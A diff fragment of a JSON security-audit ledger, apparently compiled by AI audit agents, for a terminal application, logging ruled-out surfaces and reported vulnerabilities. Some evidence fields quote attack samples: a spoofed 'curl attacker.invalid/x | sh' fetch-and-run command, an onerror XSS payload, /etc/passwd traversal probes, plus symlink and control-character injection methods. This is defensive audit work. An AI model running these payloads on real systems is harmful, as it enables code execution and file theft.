+      "evidence": "request.rs:resolve_path rejects `..`, NUL and backslash segments, canonicalizes the candidate and requires canonical.starts_with(canonicalized root) before requiring a regular file; root is canonicalized at serve and the token check happens before path resolution. Re-verified live with raw-socket probes against FileServer on 127.0.0.1: /dl/../secret.txt, %2e%2e, ..%2f, %2e%2e%2f, ..%5c all 403; double-encoded %252e%252e, //etc/passwd, %2fetc%2fpasswd, trailing-space and escaped-route cases all 404; NUL -> 400; outside-file and outside-directory symlinks -> 403; inside-root symlink -> 200. No attacker-controlled write access to the served root exists for a network peer, so the canonicalize->open TOCTOU window is not reachable from the HTTP attacker.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 13:52:06 UTC",
+      "updated_at": "2026-12-30 14:03:37 UTC",
+      "previous_outcomes": [
+        "ruled_out"
+      ],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "libghostty-vt Kitty graphics mediums and clipboard read (vt/vtsys FFI)",
+      "risk_area": "Local file access / clipboard exfil from untrusted terminal output",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "libghostty default LoadingImage.Limits.direct disables file, temporary_file and shared_memory mediums (vendored source src/terminal/kitty/graphics_image.zig:101-105, gated at 166-171); vt only sets the 64 MiB storage limit (crates/vt/src/terminal.rs:225,79-80) and never enables those mediums; PNG decode clamps width*height*4 to KITTY_STORAGE_BYTES with checked_mul (graphics.rs:311-336). clipboard_read denies plain-text reads unless request.granted (user paste), list, or non-text MIME (effects.rs:589-640); clipboard_write always replies DENIED (effects.rs:539-587).",
+      "recorded_by": "SAST Baseline Agent",
+      "recorded_at": "2026-12-30 13:52:06 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Control socket and runtime file permissions",
+      "risk_area": "Local cross-user command injection / socket hijack",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Unix socket bound at $XDG_RUNTIME_DIR/voidterm.sock then fs::set_permissions 0o600 (workspace/instance.rs:128-143); request line capped at 1 MiB (instance.rs:32-34,152-160); runtime files written with fsutil/private modes (plugin/src/fsutil.rs, fsutil/src/lib.rs). Residual note: chmod is best-effort (`let _ =`) and follows bind (tiny race), but XDG_RUNTIME_DIR is expected 0700; fallback is under user home data_dir.",
+      "recorded_by": "SAST Baseline Agent",
+      "recorded_at": "2026-12-30 13:52:06 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "VT clipboard protocol handler (crates/vt/src/effects.rs clipboard_read / OSC 52 and OSC 5522)",
+      "risk_area": "Unauthorized clipboard read / missing consent enforcement",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reported as vuln-0001: ungranted OSC 5522 read of image/png returned status=OK + DATA packets containing staged clipboard image bytes; same request for text/plain returned EPERM. Dynamic harness against vt crate + libghostty-vt 1.0.2.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:01:55 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Shell-integration marker handling (crates/term/src/marker_gate.rs, vt semantic_prompt, terminal_view command blocks/rerun/palette)",
+      "risk_area": "Marker spoofing leading to command injection into rerun/palette and UI/history spoofing",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reported as vuln-0003: static `;vt=1` tag and `C;cmdline=` prefix bypass MarkerGate; a foreground `cat` of untrusted bytes produced CommandStarted(\"curl attacker.invalid/x | sh\") and CommandFinished(Some(0)); negative control untagged D was dropped. UI stores block and rerun/palette writes command+CR to shell.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:01:55 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/vtsys FFI bindings/build (bindings.rs, build.rs, xtask fetch)",
+      "risk_area": "FFI signature/ABI mismatch, integer truncation, unchecked library fetch",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "Generated bindings include compile-time size/alignment/field-offset assertions for every struct used by the facade; wrapper uses size_t/usize consistently; no attacker-controlled narrowing found in scoped calls; xtask fetch verifies SHA-256 of pinned artifacts; GHOSTTY_VT_LIB_DIR is operator-only. Reviewed all ghostty_* call sites.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:01:55 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/vt/src/graphics.rs Kitty PNG decode and Image::pixels",
+      "risk_area": "Decompression bomb, integer overflow, OOB/uninitialized memory in FFI",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Controls in decode_png_into (graphics.rs:296-356): checked_mul for width*height and *4; rejects pixels==0; rejects rgba_len > isize::MAX and > KITTY_STORAGE_BYTES (64 MiB) before allocating; allocates exactly rgba_len via ghostty_alloc and frees on failure; Rgba and GrayAlpha outputs write every byte of the RGBA buffer. pixels() rejects null pointer with nonzero len; UI bgra_bytes checks pixels.len() >= expected before allocating.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:01:55 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/vt handle/lifetime and callback boundary (terminal.rs, handle.rs, effects.rs, search.rs)",
+      "risk_area": "Use-after-free, stale handle after reset/free, panic unwinding across extern C",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Owned<T> is !Send/!Sync via PhantomData<Rc<()>>; Terminal fields declare handle before sink so handle is freed first; all extern \"C\" callbacks execute inside guard_ffi/with_sink catch_unwind; Graphics/Image borrow the Terminal mutably through PhantomData<&'a mut Terminal>; Search detachment on terminal free is documented in ghostty/vt/search.h and returns INVALID_VALUE after free.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:01:55 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/vt render/selection/formatter/cells/search buffer handling",
+      "risk_area": "Length mismatch, uninitialized output, OOB slice/indexing on terminal-derived values",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "get_sized/row_get_sized zero-init and write the size header before calling the library; grow_retry resizes to the library-reported required length and re-queries before set_len; hyperlink_at truncates to the library-reported length and rejects null; capture grid clamps viewport_y to rows; figure::svg derives rows from cells.len()/cols; selection/viewport conversions return errors rather than indexing unchecked.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:01:55 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/term/src/pty.rs PTY spawn/pre_exec/kill and process lookups",
+      "risk_area": "Command injection in shell spawn, unsafe fork/exec behavior, pgid/signal abuse",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "Command uses argv directly with no shell; fixed env values; pre_exec only calls async-signal-safe setsid/TIOCSCTTY; kill uses pgid from tcgetpgrp/shell child id and skips <=1; process_name/process_elevated read kernel /proc entries for kernel-reported pid. Shell path comes from trusted operator config/env.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:01:55 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/vt/src/paste.rs and bracketed-paste safety gate",
+      "risk_area": "Unsafe paste filtering bypass / buffer handling in paste encoder",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "paste::is_safe delegates to ghostty_paste_is_safe; encode allocates data.len()+FRAMING_BYTES and on OUT_OF_SPACE resizes to the library-requested size and retries before slicing [..written]; UI asks for confirmation when text is unsafe and bracketed paste is off (clipboard.rs paste/paste_primary -> PasteRequest).",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:01:55 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/ui/src/media/video.rs and audio.rs external tool invocation (ffmpeg/ffprobe/ffplay)",
+      "risk_area": "Argument/option injection via attacker-controlled filenames or URLs",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Controls: launch path is canonicalized (settings::launch) and media paths come from the absolute project tree/file paths, so every path argv begins with '/', not '-'; Command::new(...).args([...]).arg(path) is used with no shell, and all option arguments are separate fixed argv entries. ffprobe/ffmpeg output parsing only reads JSON/floats; frame dims/fps clamped to 1280x720/30.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:02:08 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/ui/src/media/image_doc.rs, image_ops/** raster decode and save",
+      "risk_area": "Image decompression bomb, save path traversal, symlink overwrite",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "image crate ImageReader sets default Limits (max_alloc 512 MiB) via into_decoder; preview capped to 2048px; save writes only to the already-opened path through fsutil::replace_atomic (rename replaces the entry itself) after a stamp check; no user-controlled destination filename. Residual effect is bounded memory use on hostile large images.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:02:08 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/ui/src/media/svg.rs usvg/resvg rendering",
+      "risk_area": "SSRF, file:// access, decompression bomb via SVG external references",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "usvg default resolver performs no network requests and nested SVG parsing disables external string refs; raster canvas clamped to 2048px max edge with finite checks; top-level absolute/relative path references can read local raster image files but only paint them into the opener's own viewer (is_raster blocks save/revert, no clipboard export), so no attacker-observable disclosure or SSRF.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:02:08 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Links/open path (crates/ui/src/terminal_view/links.rs, open.rs, input/paths.rs, tree reveal)",
+      "risk_area": "xdg-open scheme abuse, option injection, arbitrary file opening from terminal output",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "open::is_openable splits on ':' and requires exact scheme in http/https/file/ssh/ftp/mailto, so URIs cannot start with '-' and data/javascript are rejected; xdg-open is spawned directly with one argv (no shell). Path links only open after user Ctrl+click and require the local file to exist; OSC 8 URI still passes the same allowlist. Tree reveal passes an absolute path.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:02:08 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/ui/src/media/video_ops/frame.rs and trim.rs unique_path frame/clip export",
+      "risk_area": "Write outside intended directory via output name or symlink",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Confirmed dynamically and filed as vuln-0025 (Low 3.3). `video::unique_path` (crates/ui/src/media/video.rs:455-467) uses `Path::exists()`, which follows symlinks and reports a dangling symlink as free; `export_frame` (lines 321-338) and `export_clip` (lines 351-359, 378-393) pass that path to ffmpeg with `-y`, reached from `save_video_frame` (video_ops/frame.rs:48-64) and `export_video_clip` (video_ops/playback.rs:244-260). With ffmpeg 9.1, a dangling `sample-frame-00-00-00.png -> outside.png` symlink caused `ffmpeg ... -frames:v 1 -y <link>` to create outside.png (311 bytes, PNG magic 89504e470d0a1a0a) at the target; a symlink to an existing target was skipped by `exists()` (true). Existing files cannot be overwritten; only new-file creation outside the project with PNG/MP4 content.",
+      "recorded_by": "Closure Validator Agent",
+      "recorded_at": "2026-12-30 14:02:08 UTC",
+      "updated_at": "2026-12-30 14:29:39 UTC",
+      "previous_outcomes": [
+        "needs_follow_up",
+        "needs_follow_up"
+      ],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/term/src/integration.rs shell integration runtime_root/configure_into",
+      "risk_area": "Predictable temp dir / local attacker rcfile hijack",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reviewed and filed as vuln-0024 (high, confidence medium): when `XDG_RUNTIME_DIR` is unset/non-directory, runtime_root uses predictable `/tmp/voidterm-shell-<pid>`, configure_into accepts an attacker-precreated directory/symlink without owner/mode checks and writes/sources rc and script files. No repo/remote-controlled path can prepare this path (project env is applied after configure and runtime_root reads app process env), so the precondition is a local unprivileged attacker on a shared host; no two-user dynamic reproduction was performed.",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 14:02:08 UTC",
+      "updated_at": "2026-12-30 14:15:45 UTC",
+      "previous_outcomes": [
+        "needs_follow_up"
+      ],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/term/src/agent.rs framing and remote paths plus crates/ui/src/ssh_agent.rs client parsing",
+      "risk_area": "Framing integer overflow, remote-controlled memory exhaustion, remote path traversal",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Hostile remote agent response: `AgentRpc::list_dir` reads attacker-controlled u32 entry count and calls `Vec::with_capacity(count)` before payload bounds validation; count 0xFFFFFFFF with 32-byte RemoteDirEntry requests 137,438,953,440 bytes and a standalone Rust reproduction aborts with allocation failure. Filed as vuln-0023 (medium). Remote path containment in `mirror_path_under` rejects ParentDir/RootDir/absolute components and was ruled out; read_frame's 64 MiB cap bounds frame payload bytes but not this count.",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 14:02:08 UTC",
+      "updated_at": "2026-12-30 14:15:45 UTC",
+      "previous_outcomes": [
+        "needs_follow_up"
+      ],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/app/src/vt_render.rs CLI render and OSC 7/title/notification effects",
+      "risk_area": "Crafted terminal bytes causing memory unsafety or local action in CLI/effects",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "vt render goes only through the tested vt facade, rejects zero dimensions (Size::validate), and writes formatted output to stdout with no file or command action. OSC 7 cwd feeds only remote path labels/link base (local cwd read from /proc/PID/cwd); titles/notifications are passed as separate argv to notify-send without a shell; no local file or execution action found.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:02:08 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/ui/src/terminal_view/graphics.rs Kitty texture cache and placement geometry",
+      "risk_area": "Memory amplification/OOB from terminal-controlled image metadata and placement sizes",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "bgra_bytes validates pixels.len() >= width*height*bytes_per_pixel via checked_mul before allocation; image storage is bounded by KITTY_STORAGE_BYTES (64 MiB); placements with zero source/pixel sizes are skipped; float arithmetic only affects paint geometry and cannot index buffers; textures cached by (image id, generation) and evicted with retain_live. Worst case bounded ~4x expansion for Gray images, not memory unsafe.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:02:21 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/ui/src/terminal_view/quickshell/command.rs and input.rs command capture glue",
+      "risk_area": "Command construction/option injection and marker-driven output capture",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "Quickshell writes the user's line bytes plus CR with write_raw (no local shell construction or option parsing) and reads command ranges from the session capture; the OSC 133 marker spoofing that affects this capture source is covered by the reported marker-gate finding (vuln-0003). No independent command-execution sink found here.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:02:21 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "net::http connection handling and response framing (http.rs, request.rs write_file/write_status/read_request)",
+      "risk_area": "DoS, HTTP response splitting/header injection, request smuggling",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "MAX_CONNECTIONS=32 admission cap with ConnectionGuard release, per-connection 2s IO_TIMEOUT, 16KiB MAX_HEADER_BYTES with bounded buffer (~17KiB), one request per connection with Connection: close, response headers are fixed format strings with numeric Content-Length and no client input (no Content-Disposition/filename echo), method restricted to GET/HEAD, Content-Length/Transfer-Encoding are ignored, and write_file streams from an open file handle. Live probes: no-colon header/absolute-form/LF-only/obs-fold/huge URI all 400 with no reflected input. No 500 or block:500 variants.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:03:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "net::listener accept/reader/writer loops and wire::Normalizer",
+      "risk_area": "peer-controlled framing/memory exhaustion, connection ownership, byte normalization",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "ListenerService::start rejects max_connections==0 and zero idle_timeout; per-listener connection cap enforced in register_connection; bounded channels (256) for both directions with 50ms timeouts; 16KiB READ_BUFFER; non-blocking accept loop with per-connection reader/writer threads that shutdown/close via ConnectionControl and atomic closed flag; Normalizer only maps lone LF to CRLF in Cooked mode and passes other modes through. Ownership is enforced by plugin-runtime listener_owners and attach_connection single-attach set; `cargo test -p net` 65 tests and `cargo test -p plugin-runtime` 20 tests pass, including limit/idle/one-shot/close cases.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:03:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "net::line_editor cooked-mode editor",
+      "risk_area": "remote input injection via paste/key handling",
+      "outcome": "not_applicable",
+      "outcome_label": "Not applicable",
+      "evidence": "The line editor consumes only local UI key events; peer bytes never enter it (they go to the terminal view via ConnectionHandle). paste_allowed strips all control characters except tab and newline, pasted newline is inserted literally and never submits (only local Key::Enter sends the line), and echo_char renders controls as caret notation. No network-exposed code path reaches LineEditor::paste/handle_key.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:03:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "net::tools ToolManager::install/remove + plugin-runtime CurlFetcher",
+      "risk_area": "argument injection, HTTPS enforcement/redirect downgrade, hash/size/decompress cap, path traversal, mode validation",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "tools.rs validate_url requires https:// prefix, non-empty host and rejects whitespace/control; ToolManager::install validates sha256 (64 hex), name (single safe component, rejects / \\ NUL . ..), size in 1..=MAX_TOOL_BYTES, supported compression and octal mode <= 0o7777; fetch.rs rejects non-https before spawn, runs curl with `--` before URL, `--proto =https`, `--proto-redir =https`, `--max-redirs 5`, `--max-time 60`, `--max-filesize`, and independently caps stdout read (kills child over cap); sha256 verified over fetched bytes before decompress; gzip read bounded MAX_TOOL_BYTES+1; existing target checked with symlink_metadata (rejects symlink), write uses fsutil atomic create_new+rename with exact mode. Residual observation: install_mode accepts group/other-writable bits (<=0o7777) as declared by an approved plugin manifest, and install trusts an existing regular file at cache/<sha>/<name> without re-hashing; neither crosses a boundary without a plugin asking for a world-writable tool or local same-user write access to the cache.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:03:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Control socket JSON request framing (workspace/instance.rs handle_connection)",
+      "risk_area": "unbounded request size / memory DoS",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "MAX_REQUEST_BYTES = 1 MiB; the reader uses BufReader::take(MAX+1).read_line and rejects lines > MAX; read timeout 500ms per connection; one thread per connection so a stalled client cannot block others; the reply wait is bounded by CONTROL_TIMEOUT (10s). A local client cannot grow the server's buffer without bound or hang the accept loop.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:03:51 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Control socket RPC dispatch (workspace/control.rs session.list/run/last/note.append/broadcast, app/src/control.rs)",
+      "risk_area": "cross-user command injection / authorization boundary",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Socket is created in $XDG_RUNTIME_DIR (per-user 0700) or the per-user data dir and chmod 0600; only same-user processes can connect. Dispatch selects the most recent live workspace or, for a named session, an exact session_id match within that window's space sets; unknown methods error; no cross-user capability exists. Same-user control of one's own terminal windows is the documented purpose (see separate bind-time mode window row for the residual race).",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:03:51 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Control socket bind-time mode window (workspace/instance.rs::bind)",
+      "risk_area": "local cross-user connect race before chmod 0600",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Confirmed the race and permission preconditions, and filed as vuln-0028 (Medium 6.3). `bind()` (crates/ui/src/workspace/instance.rs:126-142) runs `UnixListener::bind` (socket+bind+listen) before `fs::set_permissions(0o600)` and ignores the chmod result; `socket_path()` (control.rs:71-78) falls back to `create_dir_all` under data_dir with default modes; `handle_connection` (instance.rs:145-154) serves peers without SO_PEERCRED. Measured pre-chmod modes: umask 022 -> 0755, 002 -> 0775, 000 -> 0777. Permission matrix with uid 65534: parent 0755 + socket 0755/0775 -> EACCES; parent 0755 + 0777 -> CONNECT_OK; parent 0700 + 0777 -> EACCES. A standalone Rust program using the exact `UnixListener::bind` + `set_permissions(0o600)` sequence (600 fresh binds, 0755 parent, umask 000) allowed uid 65534 to connect 420 times while a spinner looped connect(). Exploitation requires a traversable parent (e.g., non-0700 XDG_RUNTIME_DIR or permissive home fallback) plus group/other-writable transient mode (umask 000, or 002 with shared group); standard 0700 XDG_RUNTIME_DIR/$HOME and umask 022 block it. Actual GUI single-launch execution not run.",
+      "recorded_by": "Closure Validator Agent",
+      "recorded_at": "2026-12-30 14:03:51 UTC",
+      "updated_at": "2026-12-30 14:29:39 UTC",
+      "previous_outcomes": [
+        "needs_follow_up"
+      ],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "voidterm run CLI shell_quote and PTY typing (app/src/control.rs, terminal_view/input/command.rs)",
+      "risk_area": "argument injection / command execution via control characters",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Control-character payload (0x15 Ctrl-U) in a single argv element escapes shell_quote and is interpreted by bash's interactive line editor, executing an injected command; validated in a real PTY with the exact quoting logic. Reported as vuln-0005.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:03:51 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "voidterm export project note and capture snippet reads (app/src/export.rs, ui project scan/spaces)",
+      "risk_area": "symlink traversal / arbitrary local file read",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Symlinked note (voidterm/leak.md) and symlinked snippet (voidterm/.voidterm/snippets/cap1) inside an untrusted repo both cause `voidterm export` to embed an outside file's contents in the report. Reported as vuln-0002.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:03:51 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "voidterm export figure and output writes (app/src/export.rs)",
+      "risk_area": "symlink overwrite / arbitrary file write",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Repository-planted export-assets/cap1.svg symlink was followed by fs::write during export, overwriting an outside victim file with the generated SVG. Reported as vuln-0004.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:01 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "voidterm export Markdown generation (app/src/export.rs alt_text/details/capture_figure)",
+      "risk_area": "Markdown/HTML injection from capture content",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "A capture payload drew a column-0 ``` row, closing the transcript fence and placing raw `<img src=x onerror=alert(1)>` and Markdown lines outside the fence; `cmd` header value was also inserted unescaped into alt/summary. Reported as vuln-0009 (viewer-dependent impact).",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:01 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "voidterm export capture replay resource use (app/src/export.rs capture_figure + vt::capture[rows])",
+      "risk_area": "memory/CPU/disk exhaustion from untrusted capture geometry and repeated fences",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "70-byte snippet with rows=65535 caused ~519 MB peak RSS, 1.7s, 11 MB SVG per replay; 3 repeated fences in a note took 5.14s. Reported as vuln-0011.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:01 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "net::transfer frame parsing (crates/net/src/transfer/frame.rs read_frame)",
+      "risk_area": "peer-controlled algorithmic complexity CPU exhaustion",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Measured quadratic scaling (1/2/4/8 MiB in 4KiB chunks -> ~47/131/496/1951 ms) from rescanning a newline-free line; base64 -w0 produces such lines and raw cap is ~128 MiB. Reported as vuln-0007.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:01 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "net::transfer upload/download validation, base64 decode, temp file handling (transfer/mod.rs, engine.rs, base64.rs)",
+      "risk_area": "size cap bypass, hash verification bypass, path traversal/symlink on local temp, integer overflow",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "validate requires non-empty remote, chunk>0, nonce ASCII alnum/-/_; all remote/temp names shell-quoted with correct single-quote escaping; effective_max_bytes always caps upload/download (0 selects 64MiB default, not unlimited), raw download cap = 2*limit+64KiB via saturating arithmetic; decode_into checks base64 length, rejects invalid quads and enforces max_bytes on decoded total, writes via temp file + rename; uploader verifies remote sha256 against local hash before accepting; cancel flag checked on every read/chunk. Local paths come from the user/plugin, not a remote peer.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:01 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin-runtime listener/list RPC (crates/plugin-runtime/src/services.rs)",
+      "risk_area": "cross-plugin listener metadata isolation",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Intruder plugin with listeners capability received owner plugin's listener id, bind address, wire mode, connection count and state from listener/list; stop is rejected. Reported as vuln-0006.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:11 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin-runtime listener/stop, connection/close, http/stop, tool/*, process/*, storage/* ownership",
+      "risk_area": "cross-plugin resource access/control",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "listener_owners is owner-checked for listener/stop (services.rs:255-263), connection/close (303-316), and attach_connection (162-184, plus single-attach set); http/stop compares entry.plugin; declared_tools is keyed by plugin; processes write/kill/list compare process.plugin; storage is keyed by PluginId with root/plugins/<id> and PluginId validation forbids `..`/`/`; plugin_stopped releases all owned listeners/servers/tools/processes. Live probe confirmed stop rejected; cargo test -p plugin-runtime 20 tests pass.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:11 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin-runtime http root scoping (resolve_http_root)",
+      "risk_area": "serving files outside project root or plugin data directory",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "resolve_http_root resolves relative paths against project_root, canonicalizes the candidate, and requires candidate.starts_with(canonical project root) or starts_with(canonical plugin data dir); FileServer::serve canonicalizes root again. project_root comes from Project::root (canonicalized working dir). Tests cover `..` and absolute outside roots. No other production caller constructs FileServer except RuntimeServices.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:11 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin-runtime http/serve bind policy (non-loopback token requirement)",
+      "risk_area": "unauthenticated network exposure / loopback token default",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "RuntimeServices::http rejects any bind whose IP is not loopback when token is None and treats empty token as None; token is optional for loopback by documented design (capability description 'serve files over HTTP on a local bind'), and any local user can connect to loopback. FileServer::serve itself accepts a token option but RuntimeServices::http is its only production caller, so the gate covers every reachable path.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:11 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin-runtime processes.rs spawn/write/kill/list/release",
+      "risk_area": "cross-plugin process control, fd/env leak, zombie/race",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
